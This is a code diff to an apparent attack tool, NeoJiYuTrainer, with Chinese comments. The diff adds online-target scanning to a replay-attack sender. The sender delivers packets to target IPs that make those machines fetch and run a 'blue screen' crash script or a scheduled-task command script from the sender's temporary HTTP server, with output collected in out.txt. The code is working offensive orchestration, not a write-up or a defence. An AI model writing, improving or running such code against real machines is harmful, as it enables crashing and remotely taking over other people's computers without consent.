@@ -3,6 +3,7 @@
 
 from math import isfinite
 
+from NeoJiYuTrainer.Features.Scan import Service as scan_service
 from NeoJiYuTrainer.Packets import BlueScreen as packets_blue_screen
 from NeoJiYuTrainer.Packets import Elevated as packets_elevated
 from NeoJiYuTrainer.Shared.Logs import Cli as cli_log
@@ -130,8 +131,18 @@ def run_send(arguments):
     # 失败后服务仍要等 300 秒才关闭。
     if not getattr(arguments, "ip", None):
         raise ValueError("请填写目标地址（-ip）")
-    target_hosts = get_ip(arguments.ip)
+    raw_targets = get_ip(arguments.ip)
     _validate_send_arguments(arguments)
+
+    def report(message):
+        cli_log.report(message, "重放攻击")
+
+    targets, scanned = scan_service.resolve_online_targets(
+        arguments.ip,
+        raw_targets,
+        emit=report,
+        category="重放攻击",
+    )
     send_list = create_send_packets(arguments)
     if send_list:
         log.info(
@@ -150,20 +161,22 @@ def run_send(arguments):
             log.debug("蓝屏载荷", "发送", packets_blue_screen.payload_hint())
         if getattr(arguments, "c", ""):
             log.debug("计划任务载荷", "发送", packets_elevated.payload_hint())
+        send_options = {"hosts": targets} if scanned else {}
         outcome = send_tracked(
             send_list,
             arguments.ip,
             arguments.p,
             arguments.l,
             arguments.t,
-            report=lambda message: cli_log.report(message, "重放攻击"),
+            report=report,
+            **send_options,
         )
         print_delivery(outcome)
         if getattr(arguments, "e", "") == "b":
             # 脚本挂在本机 HTTP 服务上，进程退出前要留时间给目标取回。
-            wait_seconds = max(15, min(90, len(target_hosts)))
+            wait_seconds = max(15, min(90, len(targets)))
             if packets_blue_screen.wait_for_blue_screen(
-                timeout=wait_seconds, expected=len(target_hosts)
+                timeout=wait_seconds, expected=len(targets)
             ):
                 print("目标已取回蓝屏脚本")
             else:
@@ -171,14 +184,14 @@ def run_send(arguments):
                     "等待目标取回蓝屏脚本超时",
                     "发送",
                     "目标数：%d；等待：%d 秒；请确认目标能访问本机临时端口"
-                    % (len(target_hosts), wait_seconds),
+                    % (len(targets), wait_seconds),
                 )
                 print("等待目标取回蓝屏脚本超时，请确认目标能访问本机的临时端口")
         if getattr(arguments, "c", ""):
             # 命令同样挂在临时服务上，退出前等目标取回脚本。
-            wait_seconds = max(15, min(300, len(target_hosts) * 2))
+            wait_seconds = max(15, min(300, len(targets) * 2))
             if packets_elevated.wait_for_elevated(
-                timeout=wait_seconds, expected=len(target_hosts)
+                timeout=wait_seconds, expected=len(targets)
             ):
                 print("目标已取回计划任务脚本，执行输出在公共目录的 out.txt")
             else:
@@ -186,7 +199,7 @@ def run_send(arguments):
                     "等待目标取回计划任务脚本超时",
                     "发送",
                     "目标数：%d；等待：%d 秒；请确认目标能访问本机临时端口"
-                    % (len(target_hosts), wait_seconds),
+                    % (len(targets), wait_seconds),
                 )
                 print("等待目标取回计划任务脚本超时，请确认目标能访问本机的临时端口")
     else:
